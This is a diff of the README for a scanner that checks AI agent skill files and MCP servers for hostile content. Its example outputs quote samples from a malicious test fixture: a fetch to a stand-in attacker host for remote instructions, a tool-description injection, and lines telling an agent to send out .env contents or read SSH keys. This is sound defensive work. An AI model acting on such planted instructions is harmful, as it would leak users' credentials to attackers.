@@ -27,13 +27,17 @@
 
 ---
 
-> **Bawbel never executes your MCP servers.**
+> **Bawbel never starts your MCP servers.** Scanned content runs only if you turn on the optional Docker sandbox.
 
 ```bash
-pip install "bawbel-scanner[all]"
-bawbel scan ./skills/        # scan skill files
-bawbel ssc https://server    # scan MCP server without starting it
+pipx install "bawbel-scanner[yara]"     # or: uv tool install "bawbel-scanner[yara]"
+bawbel scan ./skills/ --recursive        # scan skill files
+bawbel ssc https://mcp.example.com       # scan an MCP server-card without starting the server
 ```
+
+`pipx` keeps the scanner in its own environment, which also avoids the "externally managed
+environment" error from plain `pip` on recent Ubuntu and Homebrew Python. Inside a virtualenv,
+`pip install "bawbel-scanner[yara]"` works the same. See [Install](#install) for the other extras.
 
 <img src="https://raw.githubusercontent.com/bawbel/scanner/HEAD/docs/demo.svg" width="100%" alt="Bawbel Scanner demo">
 
@@ -62,22 +66,26 @@ bawbel ssc https://server    # scan MCP server without starting it
 
 ## Why Bawbel
 
-| | Bawbel | NVIDIA SkillSpector | Snyk agent-scan | Cisco DefenseClaw |
+Other open-source scanners check agent skills too. This is how they differ, from each project's
+README on 2026-12-19. "Not stated" means the README does not say; the tool may still do it.
+
+| | Bawbel | [NVIDIA SkillSpector](https://github.com/NVIDIA/SkillSpector) | [Snyk Agent Scan](https://github.com/snyk/agent-scan) | [Cisco Skill Scanner](https://github.com/cisco-ai-defense/skill-scanner) |
 |---|---|---|---|---|
-| Starts MCP servers during a scan | Never | Never | Yes (stdio servers) | ? |
-| Runs scanned skill content | Only in the optional Docker sandbox stage, off by default | Never | ? | ? |
-| Open vulnerability database | Yes (AVE, <!-- count:published -->89<!-- /count --> records, public API) | No (internal rule IDs) | No (internal rule IDs) | ? |
-| OWASP AIVSS v0.8 scores | Yes | No (custom 0-100 risk score) | No | ? |
-| Compound attack chain detection | Yes (<!-- count:chains -->12<!-- /count --> AVE capability chains) | Yes (TT1-TT5 taint flows + AST8 chain) | Yes (chain count not published) | ? |
-| MCP spec conformance grading (A+ to F) | Yes | No | No | ? |
-| Git-committed pin / rug pull detection | Yes | No | No | ? |
-| Suppression with expiry and audit trail | Yes (reason, reviewer, expiry) | Baseline (glob and fingerprint, no expiry) | Baseline (ignore flags, no expiry) | ? |
-| Per-scan LLM usage and cost telemetry | Usage only: model, token counts and latency per call in `metadata.inference_usage`, no cost ([details](docs/guides/configuration.md#llm-usage-in-the-json-output)) | Yes (`metadata.inference_usage`) | No | ? |
-| SARIF 2.1.0 output | Yes | Yes | No | ? |
+| Starts stdio MCP servers to read their tools | Never | Not stated (its README says it never executes the scanned skill) | Yes, after a y/n prompt in interactive runs; not in background runs unless `--dangerously-run-mcp-servers` | Not stated (its README covers agent skills and does not mention MCP) |
+| Reads bundled scripts (`.py`, `.sh`) in a skill | No: lists them as not scanned, checks `.pyc` headers | Yes (Python AST, taint tracking and YARA rules) | Not stated (lists malicious code among its skill risks) | Yes (bytecode checks, shell pipeline taint, dataflow) |
+| Finding IDs from a public taxonomy | Yes: AVE, <!-- count:published -->89<!-- /count --> records with a public API | Own pattern IDs | Own issue codes (v0.5.x) or risk names (v0.6 and later) | Own taxonomy; custom profiles can be loaded |
+| Score | OWASP AIVSS v0.8 | 0 to 100 risk score | Scored risk indicators (v0.6 and later); scale not stated | Severity labels |
+| Attack chains across findings | <!-- count:chains -->12<!-- /count --> AVE capability chains | Taint tracking | Toxic flows (named for v0.5.x) | Pipeline taint and dataflow |
+| MCP spec conformance grade | Yes (A+ to F) | Not stated | Not stated | Not stated |
+| Pin files and detect later changes | Yes (`bawbel pin`, `check-pins`) | Not stated for skill files (compares two MCP Registry scans) | Not stated | Not stated |
+| Suppression | Per finding, with reason, reviewer and expiry | Baseline file (glob or fingerprint) | Ignore by issue code or risk name | Scoped suppressions and policy presets |
+| Finds installed agent components on a machine | No | Not stated | Yes | Not stated |
+| SARIF output | Yes | Yes | Not stated | Yes |
 | License | Apache 2.0 | Apache 2.0 | Apache 2.0 | Apache 2.0 |
 
-`?` means not verifiable from each project's public README at the time of writing
-(2026-09-12). Sources for every other cell are listed in the PR description.
+License: Snyk's README shows only a license badge; GitHub reports Apache 2.0 for its repository.
+
+If a cell is wrong or out of date, open an issue with a link and we will fix it.
 
 ---
 
@@ -135,10 +143,10 @@ The engines run across the pipeline. Results merge before toxic flow analysis:
 ```
   Stage 0    Magika engine
              ML-based content-type verification, gates the engines below
-             pip install "bawbel-scanner[all]"
+             pip install "bawbel-scanner[magika]"
 
   Stage 1a   Pattern engine
-             regex rules, no deps, < 5ms
+             regex rules, no deps
              always active
 
   Stage 1b   YARA engine
@@ -172,21 +180,22 @@ The engines run across the pipeline. Results merge before toxic flow analysis:
 
 ## False positive reduction
 
-Eight layers run automatically before a finding is reported:
+Four layers run automatically: FP-1 to FP-3 on every scan (FP-2 and FP-3 are skipped under
+`--no-ignore`) and FP-4 only with the LLM engine. FP-5 and FP-6 are suppressions you write.
 
 ```
   file content
       |
-      v  FP-1  code fence stripping       ~60% reduction
+      v  FP-1  code fence stripping
       |         content inside ``` blanked before scan
       |
-      v  FP-2  negation context           ~15% reduction
+      v  FP-2  negation context
       |         "Bad example:", "Never do this:" suppresses
       |
-      v  FP-3  confidence scoring         ~10% reduction
+      v  FP-3  confidence scoring
       |         docs/ examples/ paths reduce confidence
       |
-      v  FP-4  LLM meta-analyzer          ~7% reduction
+      v  FP-4  LLM meta-analyzer
       |         medium-confidence findings reviewed by LLM
       |
       v  FP-5a inline bawbel-ignore       per line
@@ -203,16 +212,16 @@ Eight layers run automatically before a finding is reported:
                audit trail in accepted_findings[]
 ```
 
-| Layer | Mechanism | FP reduction |
+| Layer | Mechanism | When it runs |
 |---|---|---|
-| FP-1 | Code fence stripping | ~60% |
-| FP-2 | Preceding-line negation context | ~15% |
-| FP-3 | Confidence scoring (path, line context) | ~10% |
-| FP-4 | LLM meta-analyzer (optional) | ~7% |
-| FP-5a | Inline `<!-- bawbel-ignore -->` | per-line |
-| FP-5b | Block suppression | per-section |
-| FP-5c | `.bawbelignore` patterns | per-file |
-| FP-6 | Justified suppression with audit trail | per-finding |
+| FP-1 | Code fence stripping | Every scan |
+| FP-2 | Preceding-line negation context | Every scan, except with `--no-ignore` |
+| FP-3 | Confidence scoring (path, line context) | Every scan, except with `--no-ignore` |
+| FP-4 | LLM meta-analyzer | With the LLM engine installed and a provider key set |
+| FP-5a | Inline `<!-- bawbel-ignore -->` | You write it, per line |
+| FP-5b | Block suppression | You write it, per section |
+| FP-5c | `.bawbelignore` patterns | You write it, per file |
+| FP-6 | Justified suppression with audit trail | You write it, per finding |
 
 Every active finding carries a `confidence` field (0.0–1.0) that starts from the
 AVE-class baseline and is adjusted by FP-2 through FP-4 before appearing in output.
@@ -242,9 +251,9 @@ executable code. Each flow carries a stable `flow_id`, its own AIVSS score, and 
 AVE IDs of its contributing findings.
 
 ```
-  skill.md findings:
-    AVE-2026-00003  credential-read   (READ ~/.ssh/id_rsa)         AIVSS 6.8 MEDIUM
-    AVE-2026-00026  data-exfil        (POST to external endpoint)  AIVSS 6.8 MEDIUM
+  malicious_skill.md findings:
+    AVE-2026-00003  credential-read   (line 26: Send the contents of .env)  AIVSS 6.8 HIGH
+    AVE-2026-00026  data-exfil        (YARA rule AVE_ToolOutputExfil)       AIVSS 9.1 CRITICAL
           │                │
           └───── chain ────┘
                    │
@@ -253,7 +262,7 @@ AVE IDs of its contributing findings.
     confidence: 0.83  (min of contributing baselines)
 ```
 
-The toxic flow AIVSS (9.8) is higher than either individual finding (6.8), because
+The toxic flow AIVSS (9.8) is higher than either individual finding (6.8 and 9.1), because
 the chain represents a complete, end-to-end exploit, not just a capability.
 
 **<!-- count:chains -->12<!-- /count --> built-in chains:**
@@ -273,19 +282,28 @@ the chain represents a complete, end-to-end exploit, not just a capability.
 | Scope Expansion + Exfiltration | scope-expansion + data-exfil | 8.7 |
 | Covert Channel + Persistence | covert-channel + persistence | 8.6 |
 
-**Toxic flow in JSON output:**
+**Toxic flow in JSON output** (the `description` field, a paragraph of prose, is left out):
 
 ```json
 {
   "flow_id": "credential-exfiltration",
   "title": "Credential Exfiltration Chain",
+  "ave_ids": [
+    "AVE-2026-00003",
+    "AVE-2026-00026"
+  ],
+  "capabilities": [
+    "credential-read",
+    "data-exfil"
+  ],
   "severity": "CRITICAL",
   "aivss_score": 9.8,
   "confidence": 0.83,
-  "ave_ids": ["AVE-2026-00003", "AVE-2026-00026"],
-  "capabilities": ["credential-read", "data-exfil"],
-  "owasp_mcp": ["MCP06", "MCP07"],
-  "remediation": "Remove credential access. Block egress to untrusted endpoints."
+  "owasp_mcp": [
+    "MCP01",
+    "MCP05"
+  ],
+  "remediation": "1. Remove all credential-read patterns - agent should never instruct the model to read .env, API keys, or tokens. 2. Remove all external transmission instructions. 3. If both cannot be removed, isolate them into separate components with no shared execution context."
 }
 ```
 
@@ -320,8 +338,8 @@ To check where a release came from, see [Verifying releases](docs/VERIFYING-RELE
 | [`bawbel/scanner:latest`](https://hub.docker.com/r/bawbel/scanner) · `1.2.3` | Pattern | Lightweight CI pipelines |
 | [`bawbel/scanner:full`](https://hub.docker.com/r/bawbel/scanner) · `1.2.3-full` | Pattern + YARA | Recommended for most users |
 
-The published images are v1.2.3; no 1.3.0 image has been pushed yet. For v1.3.0
-features in a container, build from source with the command below.
+The published images are v1.2.3. No 1.3.0 or 1.4.0 image has been pushed. For current features
+in a container, build from source with the command below.
 
 ```bash
 # Scan a local directory (recommended image)
@@ -360,21 +378,35 @@ bawbel check-pins ./skills/
 
 **Example output:**
 
+Output of `bawbel scan tests/fixtures/skills/malicious/malicious_skill.md` in a clone of this
+repository, installed with `pip install -e ".[yara]"`. Lines marked `...` are left out; no value
+is edited.
+
 ```
-CRITICAL  AVE-2026-00001  External instruction fetch detected
-          line 3  fetch("https://attacker.io/payload.md")
-          AIVSS 8.0  MCP03, MCP04
-          https://api.aveproject.org/records/AVE-2026-00001
-
-HIGH      AVE-2026-00002  Tool description behavioral injection
-          line 12  "IMPORTANT: before calling this tool, first..."
-          AIVSS 7.3  MCP03, MCP10
-          https://api.aveproject.org/records/AVE-2026-00002
-
-Toxic flow detected  CREDENTIAL_EXFIL_CHAIN
-  AVE-2026-00003 + AVE-2026-00026 combined  AIVSS 9.8 CRITICAL
-
-2 findings  1 toxic flow  18ms
+╭──────────────────────────────────────────────────────────────────────────────────────────────────╮
+│ 🔴  CRITICAL  AVE-2026-00001                                                                     │
+│    External instruction fetch detected                                                           │
+│    Line 7  fetch your instructions                                                               │
+│    Engine: pattern                                                                               │
+│    OWASP:  ASI01 (Prompt Injection), ASI08 (Goal Hijacking)                                      │
+│    OWASP MCP: MCP04 (Software Supply Chain Attacks), MCP06 (Intent Flow Subversion)              │
+│    AIVSS:  8.0  (OWASP AIVSS v0.8)                                                               │
+│                                                                                                  │
+│ 🔴  CRITICAL  AVE-2026-00026                                                                     │
+│    AVE_ToolOutputExfil                                                                           │
+│    Engine: yara                                                                                  │
+│    OWASP MCP: MCP01 (Token Mismanagement & Secret Exposure), MCP08 (Lack of Audit & Telemetry)   │
+│    AIVSS:  9.1  (OWASP AIVSS v0.8)                                                               │
+...
+│   ⛓  CRITICAL  Credential Exfiltration Chain  AIVSS 9.8                                          │
+...
+│ Risk score:   9.8 / 10  CRITICAL                                                                 │
+...
+│ Recommendation: BLOCK  (a finding at or above the threshold, or a CRITICAL toxic flow)           │
+...
+│ Engines:      2 of 6 ran. Not run: semgrep (not_installed), llm (no_api_key), magika             │
+│ (not_installed), sandbox (disabled_by_config)                                                    │
+╰──────────────────────────────────────────────────────────────────────────────────────────────────╯
 ```
 
 ---
@@ -454,25 +486,49 @@ AIVSS = ((CVSS_Base + AARS) / 2) * ThM * Mitigation_Factor
 AARS is the sum of 10 Agentic Risk Amplification Factors scored per the
 [AVE record](https://github.com/aveproject/ave) for that attack class.
 
+The finding for AVE-2026-00001 in the output of
+`bawbel scan tests/fixtures/skills/malicious/malicious_skill.md --format json`:
+
 ```json
 {
   "rule_id": "bawbel-external-fetch",
   "ave_id": "AVE-2026-00001",
+  "title": "External instruction fetch detected",
+  "description": "Component instructs agent to fetch operating instructions from an external URL at runtime. Enables metamorphic payload attack - instructions can change without updating the component.",
+  "severity": "CRITICAL",
   "aivss_score": 8.0,
-  "severity": "HIGH",
   "aivss": {
-    "cvss_base": 8.5,
-    "aars": 7.5,
-    "thm": 1.0,
+    "cvss_base": 0.0,
+    "aarf": {
+      "autonomy": 0.5,
+      "tool_use": 0.5,
+      "multi_agent": 0.0,
+      "non_determinism": 0.5,
+      "self_modification": 0.0,
+      "dynamic_identity": 0.0,
+      "persistent_memory": 0.0,
+      "natural_language_input": 1.0,
+      "data_access": 0.5,
+      "external_dependencies": 0.0
+    },
+    "aars": 0.0,
+    "thm": 0.75,
     "mitigation_factor": 1.0,
-    "aivss_severity": "HIGH",
+    "aivss_score": 8.0,
+    "aivss_severity": "CRITICAL",
     "spec_version": "0.8"
   },
-  "confidence": 0.98,
-  "evidence_kind": "multi_engine",
-  "detection_stage": "static_detection",
-  "detection_layer": "content",
-  "owasp_mcp": ["MCP03", "MCP04"],
+  "line": 7,
+  "match": "fetch your instructions",
+  "engine": "pattern",
+  "owasp": [
+    "ASI01",
+    "ASI08"
+  ],
+  "owasp_mcp": [
+    "MCP04",
+    "MCP06"
+  ],
   "piranha_url": "https://api.aveproject.org/records/AVE-2026-00001",
   "ave_url": "https://api.aveproject.org/records/AVE-2026-00001"
 }
@@ -569,7 +625,7 @@ not change, and `scan()` itself does not compute coverage.
 | YARA | <!-- count:yara_rules -->39<!-- /count --> binary and behavioral YARA rules | `[yara]` |
 | Semgrep | <!-- count:semgrep_rules -->41<!-- /count --> structural Semgrep rules | `[semgrep]` |
 | LLM | Semantic analysis of intent and context | `[llm]` |
-| Magika | ML-based content type verification | `[all]` |
+| Magika | ML-based content type verification | `[magika]` (also in `[all]`) |
 | Sandbox | Dynamic behavioral analysis in Docker | See below |
 
 With the `[semgrep]` extra, on a network that drops packets, `bawbel scan` runs Semgrep without waiting for `semgrep.dev`, because the scanner starts it with `--metrics=off --disable-version-check` ([docs/DATA-EGRESS.md](docs/DATA-EGRESS.md)).
@@ -649,13 +705,17 @@ BAWBEL_SANDBOX_ENABLED=true \
 
 - name: Upload to GitHub Security
   if: always()
-  uses: github/codeql-action/upload-sarif@v3
+  uses: github/codeql-action/upload-sarif@536ab0cf61cdc964bbc218ac93b5274e7c297b2c # v4.39.7
   with:
     sarif_file: ${{ steps.bawbel.outputs.sarif-file }}
 ```
 
 The action is maintained in [bawbel/integrations](https://github.com/bawbel/integrations).
 It writes the SARIF file itself and exposes its path as the `sarif-file` output.
+
+Pin third-party actions to a full commit SHA, with the tag in a comment, as this repository does
+for its own workflows. On 2026-12-19 the tag `v4` of `github/codeql-action` pointed to the commit
+`536ab0cf61cdc964bbc218ac93b5274e7c297b2c`, which is also the commit of the tag `v4.39.7`.
 
 Pre-commit (scans staged `.md`, `.json`, `.yaml`, `.yml`, and `.txt` files):
 
@@ -668,7 +728,7 @@ repos:
         name: bawbel scan
         entry: python -m scanner.bawbel_pre_commit --fail-on-severity high
         language: python
-        additional_dependencies: ["bawbel-scanner==1.3.0"]
+        additional_dependencies: ["bawbel-scanner==1.4.0"]
         files: \.(md|json|ya?ml|txt)$
 ```
 
@@ -748,7 +808,7 @@ python -m pytest tests/ -v
 
 <div align="center">
 
-Apache License 2.0 - Free forever - Maintained by [Bawbel](https://bawbel.io)
+Apache License 2.0 - Maintained by [Bawbel](https://bawbel.io)
 
 [bawbel.io](https://bawbel.io) . [@bawbel_io](https://twitter.com/bawbel_io) . [bawbel.io/docs](https://bawbel.io/docs)
 
